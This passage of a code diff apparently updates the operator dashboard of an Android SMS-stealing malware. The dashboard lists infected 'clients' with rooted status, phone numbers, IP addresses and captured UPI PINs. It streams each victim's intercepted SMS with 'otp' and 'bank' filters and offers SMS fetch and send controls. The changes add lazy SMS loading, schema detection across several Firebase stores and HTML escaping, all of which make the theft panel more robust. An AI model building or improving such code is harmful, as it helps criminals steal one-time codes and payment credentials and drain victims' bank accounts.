@@ -1,17 +1,49 @@
-import { databases, dbLabels } from "./config.js";
-import { ref, onValue, off, set } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+import { databases, dbLabels, dbSchemas, getConnection } from "./config.js";
+import { ref, onValue, off, set, query, limitToLast } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+import {
+    detectDatabaseLayout,
+    describeLayout,
+    fullNodePath,
+    joinPath,
+    normalizeDeviceRecord,
+    normalizeSmsEntry,
+    unwrapSmsNode
+} from "./schema.js";
+
+// ════════════════════════════════════
+// ─── TUNING CONSTANTS ───
+// ════════════════════════════════════
+const INIT_CONCURRENCY = 5;              // databases initialised in parallel (bounded pool)
+const UI_REFRESH_DEBOUNCE_MS = 150;      // debounce window for full DOM rebuilds
+const SMS_PAGE_SIZE = 200;               // limitToLast() window for lazy SMS loads
+const MAX_CACHED_SMS_DEVICES = 3;        // LRU cap for per-device SMS caches
+const MAX_RENDERED_MESSAGES = 300;       // hard cap on rendered message cards
+const INIT_TIMEOUT_MS = 4000;            // safety valve so the init pool never stalls
+const SELECTION_FLUSH_DELAY_MS = 120;    // grace period after the finger is lifted
 
 // ─── STATE (nested per DB) ───
 let currentActiveTab = 'clients';
 let selectedDeviceFilter = 'all';       // "all" OR composite key "dbName::deviceId"
 let structuralStatusFilter = 'all';
 let clientsData = {};                   // { dbName: { devId: {...} } }
-let messagesData = {};                  // { dbName: { devId: {...} } }
+let messagesData = {};                  // { dbName: { devId: {...} } } — only cached devices
 let botUsersData = {};                  // { dbName: { botId: {...} } }
 let pinsData = {};                      // { dbName: { ... } }
 let callForData = {};                   // kept for compatibility
 let isMessagesLoaded = false;
 let isClientsLoaded = false;
+let smsQuickFilter = 'all';             // 'all' | 'otp' | 'bank' | 'today'
+
+// Lazy SMS plumbing
+let activeSms = { key: null, dbName: null, devId: null, path: null, target: null };
+const smsCache = new Map();             // composite key -> { dbName, devId, entries, path, updatedAt }
+const smsState = {};                    // composite key -> { status, path, error, usedFallback }
+const loadedDbs = new Set();
+
+// Schema layer: every database is probed once and its real node paths are cached.
+const dbLayout = {};                    // dbName -> resolved layout (clients/sms/bot_users/pins)
+const simsSidecar = {};                 // dbName -> { devId: simRecord } from the SimINFO sidecar
+const smsOnlyDevices = {};              // dbName -> [devId] for databases without a clients node
 
 const DB_NAMES = Object.keys(databases);
 DB_NAMES.forEach(n => {
@@ -25,6 +57,7 @@ DB_NAMES.forEach(n => {
 const $ = id => document.getElementById(id);
 const connectionUiStatus = $('connectionStatus');
 const searchInputElement = $('panelSearchInput');
+const clearSearchBtn = $('clearSearchBtn');
 const deviceSearchInput = $('deviceSearchInput');
 const currentSelectionLabel = $('currentSelectionLabel');
 const deviceSidebarSection = $('deviceSidebarSection');
@@ -37,6 +70,8 @@ const menuDrawerToggleBtn = $('menuDrawerToggleBtn');
 const drawerBackdropOverlay = $('drawerBackdropOverlay');
 const closeDrawerBtn = $('closeDrawerBtn');
 const smsMessagesContainer = $('smsMessagesContainer');
+
+const SMS_QUICK_FILTERS = ['all', 'otp', 'bank', 'today'];
 
 // ─── HELPERS ───
 function isValidDeviceId(id) {
@@ -86,44 +121,366 @@ function getSimCount(client) {
     return 0;
 }
 
-// ─── ATTACH LISTENERS FOR EVERY DATABASE ───
-DB_NAMES.forEach(dbName => {
-    const db = databases[dbName];
+// ════════════════════════════════════
+// ─── SAFE RENDERING / FORMATTING ───
+// ════════════════════════════════════
+const HTML_ESCAPES = { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;', '`': '&#96;' };
 
-    onValue(ref(db, '/clients'), (snapshot) => {
-        clientsData[dbName] = snapshot.val() || {};
-        isClientsLoaded = true;
-        onAnyUpdate();
-    });
+// Escape untrusted database values (sender, message body, device id, dates)
+// before they are interpolated into innerHTML templates.
+function escapeHtml(value) {
+    if (value === null || value === undefined) return '';
+    return String(value).replace(/[&<>"'`]/g, ch => HTML_ESCAPES[ch]);
+}
 
-    onValue(ref(db, '/messages'), (snapshot) => {
-        messagesData[dbName] = snapshot.val() || {};
-        isMessagesLoaded = true;
-        onAnyUpdate();
-    });
+function escapeRegExp(value) {
+    return String(value).replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+}
 
-    onValue(ref(db, '/bot_users'), (snapshot) => {
-        botUsersData[dbName] = snapshot.val() || {};
-        onAnyUpdate();
-    });
+const EPOCH_STRING_RE = /^\d{9,14}$/;
+const MONTH_NAMES = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'];
 
-    onValue(ref(db, '/pins'), (snapshot) => {
-        pinsData[dbName] = snapshot.val() || {};
-    });
-});
+function pad2(n) { return n < 10 ? `0${n}` : String(n); }
 
-function onAnyUpdate() {
-    const anyLoaded = DB_NAMES.some(n => clientsData[n] && Object.keys(clientsData[n]).length >= 0);
-    connectionUiStatus.innerHTML = anyLoaded
-        ? `<span class="w-1 h-1 rounded-full bg-cyan-400"></span><span>LIVE SYNC · ${DB_NAMES.length} DB</span>`
-        : `<span class="w-1 h-1 rounded-full bg-amber-400"></span><span>CONNECTING...</span>`;
-    calculateDashboardMetrics();
-    calculateBotCount();
+// Turn numbers / numeric strings into epoch milliseconds without ever
+// producing NaN. Returns null when the value is not a plausible timestamp.
+function coerceEpochMs(value) {
+    let num = null;
+    if (typeof value === 'number' && Number.isFinite(value)) {
+        num = value;
+    } else if (typeof value === 'string' && EPOCH_STRING_RE.test(value.trim())) {
+        num = Number(value.trim());
+    }
+    if (num === null || !Number.isFinite(num) || num <= 0) return null;
+    if (num < 1e11) num *= 1000;          // 10-digit seconds -> ms
+    if (num < 1e12 || num > 1e14) return null;  // implausible epoch
+    return Math.round(num);
+}
+
+// Parse numeric timestamps, numeric strings and ISO/date strings.
+function parseDateValue(raw) {
+    if (raw === null || raw === undefined || raw === '') return null;
+    if (raw instanceof Date) return Number.isNaN(raw.getTime()) ? null : raw;
+
+    const epoch = coerceEpochMs(raw);
+    if (epoch !== null) {
+        const date = new Date(epoch);
+        return Number.isNaN(date.getTime()) ? null : date;
+    }
+
+    if (typeof raw !== 'string') return null;
+    const text = raw.trim();
+    if (!text) return null;
+
+    // "2024-05-01 10:22:31" -> "2024-05-01T10:22:31"
+    const isoish = text.replace(/^(\d{4}-\d{2}-\d{2})[ T](\d{2}:\d{2}(?::\d{2})?)/, '$1T$2');
+    let date = new Date(isoish);
+    if (!Number.isNaN(date.getTime())) return date;
+
+    // "01/05/2024 10:22" (day-first, common in device logs)
+    const dmy = text.match(/^(\d{1,2})[/-](\d{1,2})[/-](\d{2,4})(?:[ ,]+(\d{1,2}):(\d{2})(?::(\d{2}))?)?/);
+    if (dmy) {
+        const year = dmy[3].length === 2 ? 2000 + Number(dmy[3]) : Number(dmy[3]);
+        date = new Date(year, Number(dmy[2]) - 1, Number(dmy[1]), Number(dmy[4] || 0), Number(dmy[5] || 0), Number(dmy[6] || 0));
+        if (!Number.isNaN(date.getTime())) return date;
+    }
+
+    date = new Date(text);
+    return Number.isNaN(date.getTime()) ? null : date;
+}
+
+// Safe date formatter — never renders "Invalid Date".
+function formatSmsDate(raw) {
+    const date = parseDateValue(raw);
+    if (!date) {
+        return typeof raw === 'string' && raw.trim() ? raw.trim() : '—';
+    }
+    const day = pad2(date.getDate());
+    const month = MONTH_NAMES[date.getMonth()] || '';
+    const year = date.getFullYear();
+    return `${day} ${month} ${year} · ${pad2(date.getHours())}:${pad2(date.getMinutes())}`;
+}
+
+// Best-effort sort key for a message entry.
+function resolveMessageTimestamp(entry, msgKey, normalizedDate = null) {
+    const keyEpoch = coerceEpochMs(msgKey);
+    if (keyEpoch !== null) return keyEpoch;
+
+    const dateEpoch = coerceEpochMs(normalizedDate);
+    if (dateEpoch !== null) return dateEpoch;
+
+    const parsedDate = parseDateValue(normalizedDate);
+    if (parsedDate) return parsedDate.getTime();
+
+    const numericFields = ['ts', 'timestamp', 'id', 'receivedAt', 'recivedDate'];
+    for (const field of numericFields) {
+        const epoch = coerceEpochMs(entry ? entry[field] : null);
+        if (epoch !== null) return epoch;
+    }
+
+    const date = parseDateValue(entry ? (entry.dateTime || entry.time || entry.date || entry.recivedDate) : null);
+    return date ? date.getTime() : 0;
+}
+
+// Escape the raw value first, then wrap every matched word in <mark>.
+// Tokens are matched longest-first so "verification code" wins over "code".
+function highlightMatch(value, tokens) {
+    const escaped = escapeHtml(value === null || value === undefined ? '' : value);
+    if (!tokens || tokens.length === 0) return escaped;
+
+    const needles = Array.from(new Set(
+        tokens
+            .map(token => String(token || '').toLowerCase())
+            .filter(token => token && !/[&<>"'`]/.test(token))
+    )).sort((a, b) => b.length - a.length);
+
+    if (needles.length === 0) return escaped;
+
+    const pattern = needles.map(escapeRegExp).join('|');
+    return escaped.replace(new RegExp(`(${pattern})`, 'gi'), '<mark class="sms-highlight">$1</mark>');
+}
+
+function getSearchTokens() {
+    const raw = searchInputElement ? searchInputElement.value : '';
+    return String(raw || '').toLowerCase().split(/\s+/).filter(Boolean);
+}
+
+// ════════════════════════════════════
+// ─── SELECTION AWARE RENDERING ───
+// ════════════════════════════════════
+let pointerHeld = false;
+let pendingRefresh = false;
+let refreshTimer = null;
+let flushTimer = null;
+
+function hasActiveTextSelection() {
+    const selection = typeof window.getSelection === 'function' ? window.getSelection() : null;
+    if (!selection || selection.isCollapsed) return false;
+    return String(selection.toString() || '').trim().length > 0;
+}
+
+function isTextInteractionActive() {
+    return pointerHeld || hasActiveTextSelection();
+}
+
+// Counters stay live even while the user holds/selects text — only the heavy
+// sidebar + content rebuilds are deferred.
+function performUiRefresh() {
     generateDeviceSidebarMenu();
     renderActiveTabContent();
 }
 
+function scheduleUiRefresh() {
+    if (isTextInteractionActive()) {
+        pendingRefresh = true;
+        return;
+    }
+    if (refreshTimer) clearTimeout(refreshTimer);
+    refreshTimer = setTimeout(() => {
+        refreshTimer = null;
+        if (isTextInteractionActive()) {
+            pendingRefresh = true;
+            return;
+        }
+        pendingRefresh = false;
+        performUiRefresh();
+    }, UI_REFRESH_DEBOUNCE_MS);
+}
+
+function flushPendingRefresh() {
+    if (!pendingRefresh || isTextInteractionActive()) return;
+    pendingRefresh = false;
+    scheduleUiRefresh();
+}
+
+function queueSelectionFlush() {
+    if (flushTimer) clearTimeout(flushTimer);
+    flushTimer = setTimeout(() => { flushTimer = null; flushPendingRefresh(); }, SELECTION_FLUSH_DELAY_MS);
+}
+
+function releasePointer() {
+    pointerHeld = false;
+    queueSelectionFlush();
+}
+
+document.addEventListener('pointerdown', () => { pointerHeld = true; }, { passive: true });
+document.addEventListener('pointerup', releasePointer, { passive: true });
+document.addEventListener('pointercancel', releasePointer, { passive: true });
+window.addEventListener('pointerup', releasePointer, { passive: true });
+window.addEventListener('blur', releasePointer);
+document.addEventListener('selectionchange', () => {
+    if (!isTextInteractionActive()) flushPendingRefresh();
+});
+
+// ════════════════════════════════════
+// ─── SCHEMA HELPERS ───
+// ════════════════════════════════════
+function databaseUrlFor(dbName) {
+    const connection = typeof getConnection === 'function' ? getConnection(dbName) : null;
+    if (connection && connection.url) return connection.url;
+    try {
+        const app = databases[dbName] && databases[dbName].app;
+        return (app && app.options && app.options.databaseURL) || '';
+    } catch (error) {
+        return '';
+    }
+}
+
+function layoutFor(dbName) {
+    return dbLayout[dbName] || null;
+}
+
+function clientsNodePath(dbName) {
+    const layout = layoutFor(dbName);
+    return layout ? fullNodePath(layout, 'clients') : 'clients';
+}
+
+function smsNodePath(dbName) {
+    const layout = layoutFor(dbName);
+    const smsPath = (layout && layout.smsPath) || 'messages';
+    return layout ? joinPath(layout.base, smsPath) : smsPath;
+}
+
+// Raw record straight from Firebase (used by the send-SMS layout detector).
+function rawClientRecord(dbName, devId) {
+    return (clientsData[dbName] || {})[devId] || null;
+}
+
+// Normalised record — merges the SimINFO sidecar and maps every known
+// schema variant (Info, DeviceInfo, Data, Sim1, …) onto the flat fields
+// the dashboard already renders.
+function clientRecord(dbName, devId) {
+    const raw = rawClientRecord(dbName, devId);
+    const sidecar = (simsSidecar[dbName] || {})[devId] || null;
+    if (!raw && !sidecar) return null;
+    return normalizeDeviceRecord(raw || {}, sidecar);
+}
+
+// ════════════════════════════════════
+// ─── DATABASE INIT (BOUNDED POOL) ───
+// ════════════════════════════════════
+function countEntries(value) {
+    return value && typeof value === 'object' ? Object.keys(value).length : 0;
+}
+
+function describeFirebaseError(error) {
+    if (!error) return 'Unknown database error';
+    const code = error.code ? `${error.code}: ` : '';
+    return `${code}${error.message || 'Request failed (permissions or network)'}`;
+}
+
+async function attachDatabaseListeners(dbName) {
+    // Touching `databases[dbName]` is what lazily creates the Firebase app.
+    const db = databases[dbName];
+
+    // Resolve this database's real layout (All_User/Info, user_data, /clients, …).
+    let layout = null;
+    try {
+        layout = await detectDatabaseLayout({
+            databaseUrl: databaseUrlFor(dbName),
+            db,
+            hint: (dbSchemas && dbSchemas[dbName]) || null
+        });
+    } catch (error) {
+        console.warn(`[${dbName}] schema detection failed:`, error && error.message ? error.message : error);
+    }
+    if (layout) {
+        dbLayout[dbName] = layout;
+        console.info(`[schema] ${dbName}: ${describeLayout(layout)} (${layout.source})`);
+        if (!layout.clientsPath && Array.isArray(layout.smsDeviceKeys) && layout.smsDeviceKeys.length > 0) {
+            smsOnlyDevices[dbName] = layout.smsDeviceKeys.slice(-SMS_PAGE_SIZE);
+        }
+    }
+
+    return new Promise(resolve => {
+        let settled = false;
+        let timer = null;
+        const finish = () => {
+            if (settled) return;
+            settled = true;
+            if (timer) clearTimeout(timer);
+            resolve();
+        };
+        timer = setTimeout(finish, INIT_TIMEOUT_MS);
+
+        const softError = where => error => {
+            console.warn(`[${dbName}] ${where} listener error:`, describeFirebaseError(error));
+        };
+
+        const clientsPath = clientsNodePath(dbName);
+        if (layout && layout.clientsPath) {
+            onValue(ref(db, `/${clientsPath}`), snapshot => {
+                clientsData[dbName] = snapshot.val() || {};
+                isClientsLoaded = true;
+                loadedDbs.add(dbName);
+                updateMetricsOnly();
+                scheduleUiRefresh();
+                finish();
+            }, error => {
+                softError(clientsPath)(error);
+                finish();
+            });
+        } else {
+            // No clients node anywhere — the SMS root seeds the device list.
+            isClientsLoaded = true;
+            loadedDbs.add(dbName);
+            finish();
+        }
+
+        // SimINFO / simDetails sidecar next to info-style roots.
+        if (layout && layout.simPath) {
+            const simPath = joinPath(layout.base, layout.simPath);
+            onValue(ref(db, `/${simPath}`), snapshot => {
+                simsSidecar[dbName] = snapshot.val() || {};
+                scheduleUiRefresh();
+            }, softError(simPath));
+        }
+
+        onValue(ref(db, `/${fullNodePath(layout, 'bot_users')}`), snapshot => {
+            botUsersData[dbName] = snapshot.val() || {};
+            updateMetricsOnly();
+            scheduleUiRefresh();
+        }, softError('bot_users'));
+
+        onValue(ref(db, `/${fullNodePath(layout, 'pins')}`), snapshot => {
+            pinsData[dbName] = snapshot.val() || {};
+        }, softError('pins'));
+
+        // The SMS node is intentionally NOT attached here: messages stream lazily,
+        // one device at a time, with limitToLast(SMS_PAGE_SIZE).
+    });
+}
+
+async function initDatabasePool() {
+    const queue = [...DB_NAMES];
+    const workerCount = Math.max(1, Math.min(INIT_CONCURRENCY, queue.length));
+
+    const worker = async () => {
+        while (queue.length > 0) {
+            const dbName = queue.shift();
+            try {
+                await attachDatabaseListeners(dbName);
+            } catch (error) {
+                console.warn(`[${dbName}] init failed:`, describeFirebaseError(error));
+            }
+        }
+    };
+
+    await Promise.all(Array.from({ length: workerCount }, worker));
+    scheduleUiRefresh();
+}
+
 // ─── METRICS ───
+function updateMetricsOnly() {
+    if (connectionUiStatus) {
+        connectionUiStatus.innerHTML = loadedDbs.size > 0
+            ? `<span class="w-1 h-1 rounded-full bg-cyan-400"></span><span>LIVE SYNC · ${DB_NAMES.length} DB</span>`
+            : `<span class="w-1 h-1 rounded-full bg-amber-400"></span><span>CONNECTING...</span>`;
+    }
+    calculateDashboardMetrics();
+    calculateBotCount();
+}
+
 function calculateDashboardMetrics() {
     let active = 0, total = 0;
     DB_NAMES.forEach(dbName => {
@@ -131,13 +488,14 @@ function calculateDashboardMetrics() {
         Object.keys(bucket).forEach(k => {
             if (!isValidDeviceId(k)) return;
             total++;
-            if (bucket[k] && bucket[k].status === true) active++;
+            const record = clientRecord(dbName, k);
+            if (record && record.status === true) active++;
         });
     });
     $('activeClientsCount').innerText = active;
     $('totalClientsCount').innerText = total;
 
-    // SMS count across all DBs
+    // SMS count across all DBs — counts the lazily cached devices only.
     let smsCount = 0;
     DB_NAMES.forEach(dbName => {
         const bucket = messagesData[dbName] || {};
@@ -156,10 +514,15 @@ function calculateBotCount() {
     $('botUsersCount').innerText = total;
 }
 
-// ─── DRAWER ───
+// ─── DRAWER (scroll lock) ───
 function toggleDrawer(show) {
     deviceSidebarSection.classList.toggle('-translate-x-full', !show);
     drawerBackdropOverlay.classList.toggle('hidden', !show);
+
+    // Lock the background page while the drawer is open so the device list
+    // never bleeds its scroll into the dashboard behind it.
+    document.body.style.overflow = show ? 'hidden' : '';
+    document.documentElement.style.overflow = show ? 'hidden' : '';
 }
 menuDrawerToggleBtn.addEventListener('click', () => toggleDrawer(true));
 drawerBackdropOverlay.addEventListener('click', () => toggleDrawer(false));
@@ -172,18 +535,22 @@ function generateDeviceSidebarMenu() {
     DB_NAMES.forEach(dbName => {
         Object.keys(clientsData[dbName] || {}).forEach(devId => {
             if (!isValidDeviceId(devId)) return;
-            const meta = clientsData[dbName][devId];
+            const record = clientRecord(dbName, devId);
             devices.set(makeKey(dbName, devId), {
                 dbName, devId,
-                online: !!(meta && meta.status === true)
+                online: !!(record && record.status === true)
             });
         });
-        Object.keys(messagesData[dbName] || {}).forEach(devId => {
+        const extras = [
+            ...Object.keys(messagesData[dbName] || {}),
+            ...(smsOnlyDevices[dbName] || [])
+        ];
+        extras.forEach(devId => {
             if (!isValidDeviceId(devId)) return;
             const k = makeKey(dbName, devId);
             if (!devices.has(k)) {
-                const meta = clientsData[dbName]?.[devId];
-                devices.set(k, { dbName, devId, online: !!(meta && meta.status === true) });
+                const record = clientRecord(dbName, devId);
+                devices.set(k, { dbName, devId, online: !!(record && record.status === true) });
             }
         });
     });
@@ -206,9 +573,9 @@ function generateDeviceSidebarMenu() {
 
     Object.keys(byDb).sort().forEach(dbName => {
         html += `
-            <div class="mt-3 mb-1 px-2 text-[9px] font-mono font-black tracking-widest text-cyan-500/80 uppercase flex items-center space-x-1">
+            <div class="mt-3 mb-1 px-2 text-[9px] font-mono font-black tracking-widest text-cyan-500/80 uppercase flex items-center space-x-1" title="${escapeHtml(describeLayout(layoutFor(dbName)))}">
                 <span class="material-icons text-[10px]">storage</span>
-                <span>${dbLabel(dbName)}</span>
+                <span>${escapeHtml(dbLabel(dbName))}</span>
             </div>`;
 
         byDb[dbName]
@@ -219,10 +586,10 @@ function generateDeviceSidebarMenu() {
                 const sel = selectedDeviceFilter === d.key;
                 const safeId = d.key.replace(/[^a-zA-Z0-9]/g, '_');
                 html += `
-                    <button id="dt-${safeId}" data-device-key="${d.key}" class="device-tab-item w-full text-left px-3 py-2 rounded-lg font-mono text-xs transition-all flex items-center justify-between group ${sel ? 'bg-slate-900 text-cyan-400 border border-slate-800 font-bold' : 'text-slate-500 hover:text-slate-300'}">
+                    <button id="dt-${safeId}" data-device-key="${escapeHtml(d.key)}" class="device-tab-item w-full text-left px-3 py-2 rounded-lg font-mono text-xs transition-all flex items-center justify-between group ${sel ? 'bg-slate-900 text-cyan-400 border border-slate-800 font-bold' : 'text-slate-500 hover:text-slate-300'}">
                         <div class="flex items-center space-x-1.5 overflow-hidden truncate">
                             <span class="material-icons text-xs ${d.online ? 'text-emerald-400' : 'text-slate-700'}">cell_tower</span>
-                            <span class="truncate block">${d.devId}</span>
+                            <span class="truncate block">${escapeHtml(d.devId)}</span>
                         </div>
                         <span class="w-1 h-1 rounded-full flex-shrink-0 ${d.online ? 'bg-emerald-400' : 'bg-slate-800'}"></span>
                     </button>`;
@@ -255,6 +622,9 @@ function changeDeviceFilter(key) {
 
     const smsSendBtn = document.getElementById('triggerSmsSendBtn');
     if (smsSendBtn) smsSendBtn.classList.toggle('hidden', key === 'all');
+
+    // Lazy SMS: swap the single active listener to the newly selected device.
+    syncSmsSubscription();
 
     generateDeviceSidebarMenu();
     toggleDrawer(false);
@@ -289,6 +659,8 @@ window.switchTab = function(tab) {
         }
     });
     searchInputElement.value = "";
+    toggleClearSearchButton();
+    if (tab === 'messages') syncSmsSubscription();
     renderActiveTabContent();
 };
 
@@ -297,8 +669,51 @@ window.switchTab = function(tab) {
     if (btn) btn.addEventListener('click', () => window.switchTab(t));
 });
 
-searchInputElement.addEventListener('input', () => executeClientSideSearch());
+// ─── SEARCH BAR ───
+function toggleClearSearchButton() {
+    if (!clearSearchBtn) return;
+    const hasValue = !!(searchInputElement && searchInputElement.value.length > 0);
+    clearSearchBtn.classList.toggle('hidden', !hasValue);
+}
+
+function executeClientSideSearch() {
+    // Search is applied while re-rendering, so matches can be highlighted.
+    scheduleUiRefresh();
+}
+
+searchInputElement.addEventListener('input', () => {
+    toggleClearSearchButton();
+    executeClientSideSearch();
+});
+
+if (clearSearchBtn) {
+    clearSearchBtn.addEventListener('click', () => {
+        if (searchInputElement) searchInputElement.value = '';
+        toggleClearSearchButton();
+        renderActiveTabContent();
+    });
+}
+
 deviceSearchInput.addEventListener('input', () => filterSidebarDeviceList());
+
+// ─── SMS QUICK FILTER CHIPS ───
+function updateQuickFilterChips() {
+    SMS_QUICK_FILTERS.forEach(f => {
+        const btn = $('smsFilterBtn-' + f);
+        if (!btn) return;
+        btn.classList.toggle('sms-chip-active', smsQuickFilter === f);
+    });
+}
+
+SMS_QUICK_FILTERS.forEach(filter => {
+    const btn = $('smsFilterBtn-' + filter);
+    if (!btn) return;
+    btn.addEventListener('click', () => {
+        smsQuickFilter = filter;
+        updateQuickFilterChips();
+        renderActiveTabContent();
+    });
+});
 
 // ─── SMS FETCH ───
 triggerSmsFetchBtn.addEventListener('click', async () => {
@@ -344,8 +759,7 @@ function renderActiveTabContent() {
             else $('clientsContainer').innerHTML = `<div class="col-span-full status-placeholder">Loading hardware profiles...</div>`;
             break;
         case 'messages':
-            if (isMessagesLoaded) generateSmsHubView();
-            else smsMessagesContainer.innerHTML = `<div class="status-placeholder">Loading message logs...</div>`;
+            generateSmsHubView();
             break;
         case 'bots':
             generateBotsView();
@@ -361,13 +775,14 @@ function renderActiveTabContent() {
 // ════════════════════════════════════
 function generateClientsView() {
     const container = $('clientsContainer');
+    const tokens = getSearchTokens();
 
     const flat = [];
     DB_NAMES.forEach(dbName => {
         const bucket = clientsData[dbName] || {};
         Object.keys(bucket).forEach(devId => {
             if (!isValidDeviceId(devId)) return;
-            flat.push({ dbName, devId, item: bucket[devId], key: makeKey(dbName, devId) });
+            flat.push({ dbName, devId, key: makeKey(dbName, devId) });
         });
     });
 
@@ -379,8 +794,9 @@ function generateClientsView() {
     flat.sort((a, b) => a.dbName.localeCompare(b.dbName) || a.devId.localeCompare(b.devId));
 
     let html = '';
-    flat.forEach(({ dbName, devId, item, key }) => {
+    flat.forEach(({ dbName, devId, key }) => {
         if (selectedDeviceFilter !== 'all' && selectedDeviceFilter !== key) return;
+        const item = clientRecord(dbName, devId);
         if (!item) return;
 
         const isOnline = item.status === true;
@@ -399,7 +815,7 @@ function generateClientsView() {
 
         const phoneNumbers = getPhoneNumbers(item);
         const phoneDisplay = phoneNumbers
-            ? phoneNumbers.map((n, i) => `<span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">SIM${i+1}: ${n}</span>`).join(' ')
+            ? phoneNumbers.map((n, i) => `<span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">SIM${i+1}: ${escapeHtml(n)}</span>`).join(' ')
             : `<span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">📱 —</span>`;
 
         const providerDisplay = getProviderLabel(item);
@@ -407,19 +823,22 @@ function generateClientsView() {
         const simCount = getSimCount(item);
         const cpuArch = item.cpu_arch || '—';
 
+        const searchBlob = `${dbName} ${devId} ${model} ${providerDisplay} ${(phoneNumbers || []).join(' ')}`.toLowerCase();
+        if (tokens.length > 0 && !tokens.every(token => searchBlob.includes(token))) return;
+
         html += `
-            <div data-id="${key}" class="client-interactive-card bg-slate-900/40 p-3 rounded-xl border ${isOnline ? 'live-glow-active border-emerald-500/20' : 'border-slate-900'} shadow flex flex-col space-y-2.5 cursor-pointer" data-search-blob="${dbName.toLowerCase()} ${devId.toLowerCase()} ${model.toLowerCase()}">
+            <div data-id="${escapeHtml(key)}" class="client-interactive-card bg-slate-900/40 p-3 rounded-xl border ${isOnline ? 'live-glow-active border-emerald-500/20' : 'border-slate-900'} shadow flex flex-col space-y-2.5 cursor-pointer" data-search-blob="${escapeHtml(searchBlob)}">
                 <div class="flex items-start justify-between gap-2">
                     <div class="overflow-hidden flex-1 min-w-0">
                         <div class="text-[9px] font-mono font-bold text-slate-500 tracking-wider flex items-center space-x-1.5 uppercase flex-wrap gap-y-1">
                             <span class="material-icons text-[10px] text-cyan-400">touch_app</span>
-                            <span class="bg-cyan-500/10 text-cyan-400 border border-cyan-500/20 px-1 py-0.5 rounded text-[8px] font-bold">${dbLabel(dbName)}</span>
+                            <span class="bg-cyan-500/10 text-cyan-400 border border-cyan-500/20 px-1 py-0.5 rounded text-[8px] font-bold">${escapeHtml(dbLabel(dbName))}</span>
                             ${isRooted ? `<span class="bg-rose-500/10 text-rose-400 border border-rose-500/10 px-1 py-0.5 rounded text-[8px] font-bold">ROOTED</span>` : ''}
                             ${simCount > 1 ? `<span class="bg-purple-500/10 text-purple-400 border border-purple-500/10 px-1 py-0.5 rounded text-[8px] font-bold">${simCount}SIM</span>` : ''}
                             ${item.isSdCard ? `<span class="bg-blue-500/10 text-blue-400 border border-blue-500/10 px-1 py-0.5 rounded text-[8px] font-bold">SD</span>` : ''}
                         </div>
-                        <div class="text-xs font-bold text-slate-200 font-mono break-all mt-0.5">${devId}</div>
-                        <div class="text-[9px] text-slate-500 font-mono mt-0.5 truncate">${model}</div>
+                        <div class="text-xs font-bold text-slate-200 font-mono break-all mt-0.5">${escapeHtml(devId)}</div>
+                        <div class="text-[9px] text-slate-500 font-mono mt-0.5 truncate">${escapeHtml(model)}</div>
                     </div>
                     <span class="text-[9px] font-bold px-1.5 py-0.5 rounded flex-shrink-0 ${isOnline ? 'bg-emerald-500/10 text-emerald-400 border border-emerald-500/10' : 'bg-slate-800 text-slate-500 border border-slate-700'}">
                         ${isOnline ? 'ONLINE' : 'OFFLINE'}
@@ -429,37 +848,37 @@ function generateClientsView() {
                 <div class="grid grid-cols-3 gap-1.5 text-center font-mono text-[11px]">
                     <div class="bg-slate-950/60 p-1.5 rounded-lg border border-slate-900">
                         <div class="text-[8px] text-slate-500 uppercase font-sans font-bold">Battery</div>
-                        <div class="text-slate-200 font-bold mt-0.5">${battery}%</div>
+                        <div class="text-slate-200 font-bold mt-0.5">${escapeHtml(battery)}%</div>
                     </div>
                     <div class="bg-slate-950/60 p-1.5 rounded-lg border border-slate-900">
                         <div class="text-[8px] text-slate-500 uppercase font-sans font-bold">Storage</div>
-                        <div class="text-cyan-400 font-bold mt-0.5">${storage}</div>
+                        <div class="text-cyan-400 font-bold mt-0.5">${escapeHtml(storage)}</div>
                     </div>
                     <div class="bg-slate-950/60 p-1.5 rounded-lg border border-slate-900">
                         <div class="text-[8px] text-slate-500 uppercase font-sans font-bold">Android</div>
-                        <div class="text-slate-400 font-bold mt-0.5">${androidVer}</div>
+                        <div class="text-slate-400 font-bold mt-0.5">${escapeHtml(androidVer)}</div>
                     </div>
                     ${item.sdkV ? `
                     <div class="bg-slate-950/60 p-1.5 rounded-lg border border-slate-900">
                         <div class="text-[8px] text-slate-500 uppercase font-sans font-bold">SDK</div>
-                        <div class="text-slate-400 font-bold mt-0.5">${item.sdkV}</div>
+                        <div class="text-slate-400 font-bold mt-0.5">${escapeHtml(item.sdkV)}</div>
                     </div>` : ''}
                     <div class="bg-slate-950/60 p-1.5 rounded-lg border border-slate-900">
                         <div class="text-[8px] text-slate-500 uppercase font-sans font-bold">Arch</div>
-                        <div class="text-slate-400 font-bold mt-0.5 truncate">${cpuArch}</div>
+                        <div class="text-slate-400 font-bold mt-0.5 truncate">${escapeHtml(cpuArch)}</div>
                     </div>
                     ${upipin ? `
                     <div class="bg-amber-500/10 p-1.5 rounded-lg border border-amber-600/30 col-span-3">
                         <div class="text-[8px] text-amber-400 uppercase font-sans font-bold">🔑 UPI PIN</div>
-                        <div class="text-amber-300 font-bold mt-0.5 text-xs tracking-widest select-all">${upipin}</div>
+                        <div class="text-amber-300 font-bold mt-0.5 text-xs tracking-widest select-text">${escapeHtml(upipin)}</div>
                     </div>` : ''}
                 </div>
 
                 <div class="flex flex-wrap gap-1 text-[9px] text-slate-500 font-mono border-t border-slate-800/40 pt-2">
                     ${phoneDisplay}
-                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">📡 ${providerDisplay}</span>
-                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">🌐 ${ipAddr}</span>
-                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">📅 ${joined}</span>
+                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">📡 ${escapeHtml(providerDisplay)}</span>
+                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">🌐 ${escapeHtml(ipAddr)}</span>
